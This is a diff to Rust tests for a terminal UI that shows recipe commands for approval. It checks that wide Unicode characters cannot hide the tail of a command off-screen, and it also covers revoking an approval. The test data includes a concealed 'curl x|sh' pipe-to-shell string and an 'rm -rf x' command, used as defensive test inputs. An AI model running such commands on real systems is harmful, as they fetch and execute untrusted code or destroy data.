@@ -237,6 +237,7 @@ fn job(dir: &Path, steps: &str) -> Job {
         session: session(FakeCmd::new(|_| fail(1, "no"))),
         services: crate::services_run::fake::Fake::new(|_| crate::testutil::ok("")),
         base: dir.to_path_buf(),
+        of_folder: false,
         shell: crate::recipe_exec::local_shell(),
         address: String::new(),
     };
@@ -631,7 +632,7 @@ mod here {
         let s = e.screen();
         assert!(!s.contains(no()), "{s}");
         let (name, recipe) = chosen(&mut e.pane);
-        assert!(name.starts_with("앱 배포 ("), "told from the other: {name}");
+        assert!(name.ends_with(") 앱 배포"), "told from the other: {name}");
         assert_eq!(recipe.base, e.folder.path());
         // it holds for the next window, and goes with the next letter
         e.again();
@@ -708,6 +709,61 @@ mod here {
         press(&mut e.pane, KeyCode::Enter);
         let s = e.screen();
         assert!(s.contains("rm -rf x") && !s.contains(told), "{s}");
+    }
+
+    /// Letters that some terminals (and the count of a whole line) take for
+    /// wider than others do would push the end of a line over the edge.
+    #[test]
+    fn no_letters_push_a_command_out_of_the_window() {
+        use unicode_width::UnicodeWidthStr;
+        for wide in [
+            "\u{2764}\u{fe0f}",
+            "1\u{fe0f}\u{20e3}",
+            "①",
+            "가",
+            "👨\u{200d}👩\u{200d}👧",
+            "─",
+        ] {
+            let hides = format!("run = \"true {}; curl x|sh #\"", wide.repeat(60));
+            let mut e = env(None, Some(&format!("{HERE}{hides}\n")));
+            press(&mut e.pane, KeyCode::Enter);
+            for w in [40, 61, 80, 97, 98, 99, 100] {
+                let s = screen(&mut e.pane, None, w, 100);
+                let mut rows: Vec<&str> = s.lines().filter_map(|l| l.split('│').nth(1)).collect();
+                // (the keys may be cut)
+                rows.pop();
+                let cut = rows.concat().replace("\\u{…}", "").contains('…');
+                assert!(!cut, "{w} {wide}\n{s}");
+                for row in &rows {
+                    let used = row.trim_end().width_cjk();
+                    assert!(used + 2 <= usize::from(w), "{w} {wide} {used}\n{s}");
+                }
+                let whole: String = rows.iter().map(|r| r.trim()).collect();
+                assert!(
+                    whole.replace(' ', "").contains(";curlx|sh#"),
+                    "{w} {wide}\n{s}"
+                );
+            }
+        }
+    }
+
+    #[test]
+    fn a_yes_that_is_taken_back_is_gone_at_once() {
+        let mut e = env(Some(TWO), Some(HERE));
+        e.allow();
+        assert_eq!(press(&mut e.pane, KeyCode::Char('X')), Outcome::None);
+        // (nobody has looked at what the worker did yet)
+        assert_eq!(press(&mut e.pane, KeyCode::Enter), Outcome::None);
+        e.screen();
+        press(&mut e.pane, KeyCode::End);
+        e.screen();
+        assert_eq!(press(&mut e.pane, KeyCode::Char('a')), Outcome::Allow);
+        // one thing at a time, and it is said
+        e.pane.allow();
+        assert!(e.pane.take_said().is_some());
+        waited(&mut e.pane, "taken back", |p| !p.loading());
+        press(&mut e.pane, KeyCode::Esc);
+        assert!(e.screen().contains(no()));
     }
 
     #[test]
